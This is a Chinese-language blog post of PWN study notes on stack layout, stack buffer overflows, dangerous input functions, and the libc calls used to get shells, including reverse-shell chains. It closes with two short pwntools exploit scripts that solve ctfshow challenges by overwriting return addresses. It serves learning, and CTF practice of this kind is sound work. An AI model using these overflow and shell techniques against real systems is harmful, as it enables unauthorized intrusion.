@@ -1,0 +1,201 @@
+{
+  "title": "我的PWN学习笔记",
+  "date": "2025-05-28T20:10:30+08:00",
+  "lastmod": "2025-05-29T14:12:35+08:00",
+  "draft": false,
+  "url": "/2025/05/28/我的pwn学习笔记/",
+  "wordpress_id": 502,
+  "wordpress_source": "https://sun1028.top/2025/05/28/%e6%88%91%e7%9a%84pwn%e5%ad%a6%e4%b9%a0%e7%ac%94%e8%ae%b0/",
+  "description": "栈基础 什么是栈？ 栈是一种典型的后进先出的数据结构，，主要是压栈(push)和出栈(pop)两种操作 有栈底 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">栈基础</h1>
+<h2 class="wp-block-heading">什么是栈？</h2>
+<p class="wp-block-paragraph">栈是一种典型的后进先出的数据结构，，主要是压栈(push)和出栈(pop)两种操作</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250526190731828.png"><img alt="" class="wp-image-503" data-original="/wp-content/uploads/2025/05/image-20250526190731828.png" decoding="async" height="310" loading="lazy" sizes="auto, (max-width: 427px) 100vw, 427px" src="/wp-content/uploads/2025/05/image-20250526190731828.png" width="427"/></div></figure>
+<p class="wp-block-paragraph">有栈底和栈顶，其中栈底是固定的，不进行操作，栈是一种计算机结构</p>
+<h3 class="wp-block-heading">举一个例子</h3>
+<pre class="wp-block-code"><code>      高地址（High Address）<br/>      ┌────────────────────┐<br/>      │   函数参数         │   ← 最先压栈（call 时传的参数）<br/>      ├────────────────────┤<br/>      │   返回地址 (EIP)   │   ← 函数执行完跳回的位置<br/>      ├────────────────────┤<br/>      │   上一个 EBP       │   ← 保存上一个栈帧的基址<br/>      ├────────────────────┤<br/>      │   局部变量 buf[64] │   ← 最后压栈<br/>      └────────────────────┘<br/>      低地址（Low Address） ← ESP 栈顶指针<br/>​</code></pre>
+<p class="wp-block-paragraph">其中最先入栈的是在高地址，最后入栈的是在低地址，所谓的后进先出，就是最后进栈的会先出栈，就好比垃圾桶一样，最后扔进去的会被最先拿出来</p>
+<p class="wp-block-paragraph">入栈push：将一个数据放入栈里叫做进栈</p>
+<p class="wp-block-paragraph">出栈pop：将一个数据从栈里取出叫出栈</p>
+<p class="wp-block-paragraph">栈顶：常用寄存器ESP，ESP是栈指针寄存器，内存里放了一个指针，永远指向系统栈最上面的一个栈帧的栈顶</p>
+<p class="wp-block-paragraph">栈底：常用寄存器是EBP，EBP是基址指针寄存器，其内存放着一个指针，永远指向系统栈最上面的一个栈帧的底部</p>
+<h2 class="wp-block-heading">什么是RBP？</h2>
+<p class="wp-block-paragraph">rbp是函数调用时的基址寄存器，也叫做栈帧指针</p>
+<p class="wp-block-paragraph">他指向当前函数栈帧的底部，也就是进入函数是ESP的值</p>
+<pre class="wp-block-code"><code>调用函数后栈结构（64位）：<br/>​<br/>高地址<br/>┌────────────┐<br/>│ 参数        │<br/>├────────────┤<br/>│ 返回地址    │<br/>├────────────┤ ← RBP（基址指针）<br/>│ 局部变量    │ ← RSP（栈顶指针）<br/>└────────────┘<br/>低地址<br/>​</code></pre>
+<p class="wp-block-paragraph">其作用是</p>
+<p class="wp-block-paragraph">编译器通过rbp去找变量的位置</p>
+<p class="wp-block-paragraph">比如函数char bufp[128]，编译器会访问rbp – 0x80这个地址去访问buf</p>
+<p class="wp-block-paragraph">（其表示距离当前函数栈帧底部，往下0x80(120)个字节的位置），也就是说这是一个在栈上的局部变量的位置</p>
+<h3 class="wp-block-heading">举一个简单的例子</h3>
+<pre class="wp-block-preformatted">void func() {<br/>    char buf[16];<br/>}</pre>
+<p class="wp-block-paragraph">我们先定义好一个函数，其中函数的代码有固定地址</p>
+<p class="wp-block-paragraph">然后每次调用函数，都会动态在栈上分配内存，叫做“栈帧”</p>
+<p class="wp-block-paragraph">栈帧是临时的，其中包括：</p>
+<pre class="wp-block-preformatted">·返回地址<br/>·上一个 RBP<br/>·局部变量（比如你的 `buf[16]`）</pre>
+<p class="wp-block-paragraph">这些都是分配在栈区</p>
+<p class="wp-block-paragraph">注意rbp并不是指向函数代码，而是作为这个函数栈帧的起点</p>
+<pre class="wp-block-preformatted">rbp的值不指向函数机器码地址，而是指向本次函数调用在栈中“栈帧的底部”</pre>
+<p class="wp-block-paragraph">然后在通过rbp分配局部变量空间</p>
+<p class="wp-block-paragraph">总结一下流程</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>步骤</th><th>解释</th></tr></thead><tbody><tr><td>你定义了函数</td><td>它的代码被编译到 <code>.text</code> 段，等着别人调用</td></tr><tr><td>调用函数</td><td><code>call func</code> 指令被执行</td></tr><tr><td><code>call</code> 做的事</td><td>把返回地址压栈，然后跳到 <code>func</code> 代码</td></tr><tr><td>进入 <code>func</code></td><td><code>push rbp</code> → <code>mov rbp, rsp</code>（设栈帧起点）</td></tr><tr><td>分配局部变量</td><td><code>sub rsp, 0x20</code> 给 <code>buf</code> 留空间（向低地址）</td></tr><tr><td>执行函数体</td><td>在栈帧里操作 <code>buf</code></td></tr><tr><td>函数结束</td><td><code>mov rsp, rbp</code> → <code>pop rbp</code> → <code>ret</code> 恢复现场</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">注：其实那些寄存器换成其他的也可以，完成功能是一样的，只不过常用的是那些</p>
+<h1 class="wp-block-heading">栈的特点</h1>
+<ul class="wp-block-list">
+<li>后进先出</li>
+<li>操作受限</li>
+</ul>
+<p class="wp-block-paragraph">只能在栈顶进行压栈和出栈操作，不能直接访问栈中的任意元素</p>
+<ul class="wp-block-list">
+<li>动态调整</li>
+</ul>
+<p class="wp-block-paragraph">栈可以是固定大小的，也可以动态调整大小的，动态栈会根据需要自动调整</p>
+<h1 class="wp-block-heading">栈溢出原理</h1>
+<p class="wp-block-paragraph">栈溢出指的是程序向栈中某个变量中写入的字节数超过了这个变量本身所申请的字节数，因而导致与其相邻的栈中的变量的值被改变，这种问题是一种特定的缓冲区溢出漏洞，类似的还有堆溢出，bss段溢出等</p>
+<p class="wp-block-paragraph">简单来说：栈溢出（Stack Overflow）是指向栈中写入超过它原本容量的数据，进而覆盖了不该修改的内存区域</p>
+<p class="wp-block-paragraph">栈溢出 = 输入超长 → 覆盖返回地址 → 劫持程序执行流</p>
+<h2 class="wp-block-heading">发生栈溢出的基本条件：</h2>
+<ul class="wp-block-list">
+<li>程序必须向栈上写入数据</li>
+<li>写入的数据大小没有被良好的控制</li>
+</ul>
+<h2 class="wp-block-heading">常见的溢出函数</h2>
+<p class="wp-block-paragraph"><code>gets()</code>：此函数用于从标准输入读取一行数据，但是不检查输入字符串的长度，而是以回车来判断输入结束，因此，如果输入的数据长度超过了目标变量所能容纳的大小，就会存在溢出的风险</p>
+<p class="wp-block-paragraph"><code>scanf()</code>：这是一个格式化的输入函数，但是如果输入数据的格式或长度不符合预期，也可能导致栈溢出，特别是当使用”%s”格式符读取字符串时，如果没有限制输入的长度，就会导致栈溢出</p>
+<p class="wp-block-paragraph"><code>strcpy()</code>和<code>strcat()</code>：这两个函数分别是用于字符串复制和拼接的，他们都会遇到字符串结束符<code>\0</code>时停止操作，但是如果目标缓冲区的大小不足以容纳源字符串，就会导致栈溢出</p>
+<p class="wp-block-paragraph"><code>sprintf()</code>：该函数用于将格式化的数据写入字符串。与scanf()类似，如果目标缓冲区的大小不足以容纳格式化后的字符串，也会导致栈溢出</p>
+<h2 class="wp-block-heading">常见后门函数</h2>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>函数</th><th>类型</th><th>利用方式</th><th>难度</th><th>是否需构造参数</th></tr></thead><tbody><tr><td>system</td><td>Shell执行</td><td>简单直接执行命令</td><td>低</td><td>否</td></tr><tr><td>execve</td><td>Shell执行</td><td>高控制能力</td><td>中</td><td>是</td></tr><tr><td>fork</td><td>进程控制</td><td>多次攻击、反复尝试</td><td>低</td><td>否</td></tr><tr><td>open/read/write</td><td>文件操作</td><td>信息泄露、读取flag等</td><td>中</td><td>是</td></tr><tr><td>socket/connect/send/recv</td><td>网络后门</td><td>建立远程Shell连接</td><td>高</td><td>是</td></tr><tr><td>mprotect</td><td>内存控制</td><td>执行Shellcode绕过NX</td><td>中</td><td>是</td></tr><tr><td>dup2</td><td>I/O控制</td><td>远程Shell构造（结合execve）</td><td>中</td><td>是</td></tr><tr><td>setuid</td><td>提权</td><td>获取root权限（如果可用）</td><td>高</td><td>是</td></tr></tbody></table></figure>
+<h3 class="wp-block-heading">1. <code>system("/bin/sh")</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：调用系统的shell，执行任意命令</li>
+<li><strong>常见用途</strong>：在溢出攻击中，攻击者将返回地址覆盖为<code>system()</code>函数地址，并将<code>"/bin/sh"</code>作为参数，直接弹出一个交互式Shell</li>
+<li><strong>优点</strong>：构造简单，只需找到<code>system</code>函数地址与<code>"/bin/sh"</code>字符串地址</li>
+<li><strong>限制</strong>：依赖<code>libc</code>，且某些环境可能没有<code>/bin/sh</code></li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h3 class="wp-block-heading">2. <code>execve()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：执行指定的程序，替换当前进程</li>
+<li><strong>参数</strong>：<code>execve(const char *pathname, char *const argv[], char *const envp[])</code></li>
+<li><strong>在PWN中的利用</strong>：
+<ul class="wp-block-list">
+<li>能绕过<code>system</code>被删去的限制</li>
+<li>通常配合ROP（Return-Oriented Programming）链构造完整的参数，调用<code>execve("/bin/sh", NULL, NULL)</code></li>
+</ul>
+</li>
+<li><strong>优点</strong>：控制力更高，不依赖libc的<code>system</code>实现</li>
+<li><strong>缺点</strong>：参数构造复杂</li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h3 class="wp-block-heading">3. <code>fork()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：创建一个新子进程，子进程几乎是父进程的拷贝</li>
+<li><strong>用途</strong>：不直接构成后门，但攻击者可以用它来：
+<ul class="wp-block-list">
+<li>创建僵尸进程拖慢系统。</li>
+<li>多次尝试绕过防护（如ASLR、canary）</li>
+</ul>
+</li>
+<li><strong>补充</strong>：在某些竞态攻击（race condition）中，<code>fork()</code>用于加速漏洞触发</li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h3 class="wp-block-heading">4. <code>open()</code>, <code>read()</code>, <code>write()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：文件操作系统调用</li>
+<li><strong>用途</strong>：
+<ul class="wp-block-list">
+<li><strong>读取敏感信息</strong>（如<code>/etc/passwd</code>、flag文件）</li>
+<li><strong>写入Shellcode到文件或内存中</strong>。</li>
+<li>通常在ROP链中用于泄露信息或执行文件系统操作</li>
+</ul>
+</li>
+<li><strong>优点</strong>：适合信息泄露或旁路攻击。</li>
+<li><strong>补充</strong>：在沙箱环境中，<code>open+read+write</code>组合比执行Shell更隐蔽</li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h3 class="wp-block-heading">5. <code>socket()</code>, <code>connect()</code>, <code>send()</code>, <code>recv()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：构建网络通信，用于远程连接和数据传输</li>
+<li><strong>用途</strong>：
+<ul class="wp-block-list">
+<li>建立<strong>反弹Shell</strong>或<strong>监听后门</strong>。</li>
+<li>典型利用方式是构建ROP链，连接远程主机并将Shell I/O重定向到网络</li>
+</ul>
+</li>
+<li><strong>优势</strong>：
+<ul class="wp-block-list">
+<li>提供持久控制。</li>
+<li>可绕过某些本地限制（如无Shell命令）</li>
+</ul>
+</li>
+<li><strong>示例</strong>：
+<ul class="wp-block-list">
+<li>调用 <code>socket()</code> -&gt; <code>connect()</code> -&gt; <code>dup2()</code> -&gt; <code>execve("/bin/sh", NULL, NULL)</code></li>
+</ul>
+</li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h2 class="wp-block-heading">补充推荐函数（进阶PWN利用）</h2>
+<h3 class="wp-block-heading">6. <code>mprotect()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：修改内存页权限，通常用于将栈或堆设为可执行</li>
+<li><strong>用途</strong>：
+<ul class="wp-block-list">
+<li>在禁用NX（No eXecute）时，攻击者可将内存页改为可执行，然后跳转执行Shellcode</li>
+</ul>
+</li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h3 class="wp-block-heading">7. <code>dup2()</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：重定向文件描述符，常与<code>execve()</code>配合使用</li>
+<li><strong>用途</strong>：
+<ul class="wp-block-list">
+<li>用于重定向stdin、stdout、stderr（通常到socket），以建立远程交互式Shell</li>
+</ul>
+</li>
+</ul>
+<hr class="wp-block-separator has-alpha-channel-opacity"/>
+<h3 class="wp-block-heading">8. <code>setuid(0)</code> / <code>seteuid(0)</code></h3>
+<ul class="wp-block-list">
+<li><strong>功能</strong>：提权为root用户</li>
+<li><strong>用途</strong>：
+<ul class="wp-block-list">
+<li>在某些权限受限的环境中，攻击者利用提权调用获得root权限后执行Shell</li>
+</ul>
+</li>
+</ul>
+<h1 class="wp-block-heading">栈溢出题目</h1>
+<p class="wp-block-paragraph">最简单的ctfshowPwn 36</p>
+<p class="wp-block-paragraph">下载附件，丢进IDA里看main函数</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528195811139.png"><img alt="" class="wp-image-505" data-original="/wp-content/uploads/2025/05/image-20250528195811139.png" decoding="async" height="574" loading="lazy" sizes="auto, (max-width: 1233px) 100vw, 1233px" src="/wp-content/uploads/2025/05/image-20250528195811139.png" width="1233"/></div></figure>
+<p class="wp-block-paragraph">跟进ctfshow()函数，看到gets函数</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528195753586-1.png"><img alt="" class="wp-image-506" data-original="/wp-content/uploads/2025/05/image-20250528195753586-1.png" decoding="async" height="152" loading="lazy" sizes="auto, (max-width: 470px) 100vw, 470px" src="/wp-content/uploads/2025/05/image-20250528195753586-1.png" width="470"/></div></figure>
+<p class="wp-block-paragraph">从<code>[esp+0h] [ebp-28h] BYREF</code>可以看到是往里面输入40字节的数据，也就是上面说的局部变量的空间</p>
+<p class="wp-block-paragraph">接着看可以看到后门函数<code>get_flag</code></p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528200457115.png"><img alt="" class="wp-image-507" data-original="/wp-content/uploads/2025/05/image-20250528200457115.png" decoding="async" height="349" loading="lazy" sizes="auto, (max-width: 582px) 100vw, 582px" src="/wp-content/uploads/2025/05/image-20250528200457115.png" width="582"/></div></figure>
+<p class="wp-block-paragraph">我们所要利用的就是覆盖原本函数的返回地址，覆盖为此后门函数的返回地址</p>
+<p class="wp-block-paragraph">这里我找到<code>get_flag()</code>的地址</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528200800912.png"><img alt="" class="wp-image-509" data-original="/wp-content/uploads/2025/05/image-20250528200800912.png" decoding="async" height="68" loading="lazy" sizes="auto, (max-width: 640px) 100vw, 640px" src="/wp-content/uploads/2025/05/image-20250528200800912.png" width="640"/></div></figure>
+<p class="wp-block-paragraph">EXP：</p>
+<pre class="wp-block-preformatted">from pwn import *<br/>​<br/>context(arch='i386', os='linux', log_level='debug')<br/>​<br/>io = remote("pwn.challenge.ctf.show", 28118)<br/>​<br/>get_flag = 0x08048586  <br/>payload = b"A" * 44 + p32(get_flag)<br/>​<br/>io.sendline(payload)<br/>io.interactive()</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528200736281.png"><img alt="" class="wp-image-508" data-original="/wp-content/uploads/2025/05/image-20250528200736281.png" decoding="async" height="844" loading="lazy" sizes="auto, (max-width: 787px) 100vw, 787px" src="/wp-content/uploads/2025/05/image-20250528200736281.png" width="787"/></div></figure>
+<h2 class="wp-block-heading">Pwn37</h2>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528205534311.png"><img alt="" class="wp-image-511" data-original="/wp-content/uploads/2025/05/image-20250528205534311.png" decoding="async" height="254" loading="lazy" sizes="auto, (max-width: 676px) 100vw, 676px" src="/wp-content/uploads/2025/05/image-20250528205534311.png" width="676"/></div></figure>
+<p class="wp-block-paragraph">跟进<code>ctfshow()</code>函数</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528205609684.png"><img alt="" class="wp-image-512" data-original="/wp-content/uploads/2025/05/image-20250528205609684.png" decoding="async" height="252" loading="lazy" sizes="auto, (max-width: 494px) 100vw, 494px" src="/wp-content/uploads/2025/05/image-20250528205609684.png" width="494"/></div></figure>
+<p class="wp-block-paragraph">其中<code>read()</code>函数，读取50字节数据，实际buf为14字节的数据，存在栈溢出漏洞</p>
+<p class="wp-block-paragraph">buf从0x12开始的</p>
+<p class="wp-block-paragraph">然后又后门函数backdoor</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528205845424.png"><img alt="" class="wp-image-517" data-original="/wp-content/uploads/2025/05/image-20250528205845424.png" decoding="async" height="126" loading="lazy" src="/wp-content/uploads/2025/05/image-20250528205845424.png" width="227"/></div></figure>
+<p class="wp-block-paragraph">EXP：</p>
+<pre class="wp-block-preformatted">from pwn import *<br/>context.log_level = 'debug'<br/>io = remote('pwn.challenge.ctf.show',28128)<br/>backdoor = 0x08048521<br/>payload = b'A'*(0x12+4) + p32(backdoor)<br/>io.sendline(payload)<br/>​<br/>io.interactive()</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/05/image-20250528205829391-1-1024x592.png"><img alt="" class="wp-image-516" data-original="/wp-content/uploads/2025/05/image-20250528205829391-1-1024x592.png" decoding="async" height="592" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/05/image-20250528205829391-1-1024x592.png" width="1024"/></div></figure>
+
